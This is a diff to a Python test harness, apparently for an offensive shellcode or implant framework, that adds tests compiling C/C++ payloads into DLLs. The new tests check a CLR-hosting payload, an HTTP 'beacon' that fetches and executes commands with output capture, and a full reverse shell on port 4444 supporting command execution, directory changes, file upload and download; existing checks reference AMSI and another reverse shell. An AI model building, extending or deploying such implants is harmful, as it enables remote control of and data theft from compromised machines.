@@ -156,6 +156,51 @@ def test_forwarder():
     text, rc, alive = run(exe, seconds=10)
     assert_lines("forwarder", text, ["match=1"])
 
+def test_clr():
+    # a C++ payload that keeps STL objects alive across a CLR host call
+    # (std::regex, std::map, threads, exceptions, CLRCreateInstance)
+    exe = exe_for(cc("t96.cpp", "sc_clr.dll", cpp=True), "sc_clr.exe")
+    text, rc, alive = run(exe, seconds=14)
+    assert_lines("clr", text, ["CLR hr=00000000", "after map=51", "regex2=1", "w: end"])
+
+def test_beacon():
+    # real HTTP GET over WinHTTP + command execution + output capture
+    exe = exe_for(cc("t_beacon.c", "sc_bcn.dll", extra=("-lwinhttp",)), "sc_bcn.exe")
+    text, rc, alive = run(exe, seconds=20)
+    assert_regex("beacon", text, r"http get n=\d+")
+    assert_lines("beacon", text, ["exec len=", "bn: end"])
+    check("beacon: rc == 0", rc == 0, "rc=%s" % rc)
+
+def test_full_shell():
+    exe = exe_for(cc("shell_full.c", "sc_sh.dll"), "sc_sh.exe")
+    srv = socket.socket(); srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+    srv.bind(("127.0.0.1", 4444)); srv.listen(1); srv.settimeout(15)
+    proc = subprocess.Popen([exe])
+    ok = 0
+    try:
+        c, _ = srv.accept(); c.settimeout(5)
+        def rd():
+            try: return c.recv(8192)
+            except Exception: return b""
+        if b"pvk-shell ready" in rd(): ok += 1
+        c.sendall(b"echo hello-from-shell\r\n"); time.sleep(1.5)
+        if b"hello-from-shell" in rd(): ok += 1
+        c.sendall(b"cd\r\n"); time.sleep(1)
+        if b"pvk>" in rd(): ok += 1
+        up = os.path.join(OUT, "up_test.bin")
+        c.sendall(b"put %s 5\r\n" % up.encode()); time.sleep(0.5); c.sendall(b"ABCDE"); time.sleep(1)
+        if rd() and os.path.exists(up) and open(up, "rb").read() == b"ABCDE": ok += 1
+        c.sendall(b"get %s\r\n" % up.encode()); time.sleep(1.5)
+        if b"ABCDE" in rd(): ok += 1
+        c.sendall(b"exit\r\n"); time.sleep(0.5)
+        c.close()
+    except Exception:
+        pass
+    srv.close()
+    subprocess.run(["powershell", "-NoProfile", "-Command",
+                    "Get-Process sc_sh -ErrorAction SilentlyContinue | Stop-Process -Force"], capture_output=True)
+    check("full shell: 5/5 (banner, exec, cd, upload, download)", ok == 5, "got %d/5" % ok)
+
 def test_shell():
     exe = exe_for(cc("revc.c", "sc_rev.dll"), "sc_rev.exe")
     ok = 0
@@ -177,7 +222,7 @@ def test_shell():
 
 CHECKS = {"gmh": test_gmh, "gpa": test_gpa, "ldrfind": test_ldrfind,
           "multiexport": test_multiexport, "cpp": test_cpp, "big": test_big,
-          "amsi": test_amsi, "heavy": test_heavy, "unload": test_unload, "com": test_com, "forwarder": test_forwarder,
+          "amsi": test_amsi, "heavy": test_heavy, "unload": test_unload, "com": test_com, "forwarder": test_forwarder, "clr": test_clr, "beacon": test_beacon, "fullshell": test_full_shell,
           "shell": test_shell}
 
 def main(argv):
